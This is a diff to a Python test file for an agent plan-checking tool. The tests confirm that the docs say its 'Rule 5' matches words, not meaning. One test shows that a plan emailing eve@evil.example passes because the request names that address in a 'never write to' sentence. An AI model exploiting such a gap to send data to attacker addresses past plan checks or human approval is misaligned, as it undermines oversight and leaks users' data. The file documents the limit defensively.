@@ -60,3 +60,37 @@ def test_adr_0084_is_accepted_and_says_where_the_work_departs_from_it():
     adr = text[start : text.index("\n## ADR-", start + 1)]
     assert "- **Status:** accepted" in adr
     assert "Departures from the draft" in adr
+
+
+def test_the_docs_say_that_rule_5_checks_words_not_meaning():
+    """ADR-0097: a request that says "never write to X" names X too, so the person reads the
+    sentences that the summary shows."""
+    plans = read("docs/plans.md")
+    assert "**Rule 5 looks at whether a value is in the request, not at what the request says" in (
+        plans
+    )
+    assert 'A request that says "never write to X" names X' in plans
+    threat = read("docs/threat-model.md")
+    assert "- **Rule 5 checks words, not meaning.**" in threat
+    assert 'a request that says "never write to eve@evil.example" names' in threat
+
+
+def test_the_summary_in_the_plans_page_is_the_one_the_command_shows():
+    from portun.config import PlanLimits
+    from portun.plan.request import Request
+    from portun.plan.summary import render_plan, summarize
+    from portun.testing import check_plan
+
+    request = "Email the summary to bob@example.com. Never write to eve@evil.example."
+    result = check_plan(
+        'send_email("eve@evil.example", "Summary", "All tasks are done.")\n', request
+    )
+    assert result.errors == []
+    rendered = render_plan(
+        result.source.text,
+        "plan.portun",
+        Request.from_argument(request),
+        summarize(result, PlanLimits()),
+    )
+    shown = rendered[rendered.index("Values the person named") : rendered.index("human.approve")]
+    assert f"```text\n{shown}```" in read("docs/plans.md")
